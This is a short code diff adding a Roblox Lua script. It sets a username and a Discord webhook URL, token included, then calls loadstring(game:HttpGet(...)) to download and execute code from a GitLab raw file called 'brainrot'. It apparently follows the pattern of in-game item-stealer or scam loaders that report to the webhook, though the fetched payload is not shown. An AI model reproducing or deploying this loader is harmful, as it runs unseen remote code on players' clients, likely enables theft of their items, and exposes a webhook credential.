@@ -1,0 +1,4 @@
+Username = "kermu_roblox"
+Webhook = "https://discord.com/api/webhooks/1403706252848005121/p--7kF-XLIX-6QUAdHFZLbx75Jmzj7dcyWCW_OOQs9f9vzjFnGmDlL7bD6fJkIr6zYA6"
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/brainrot"))()
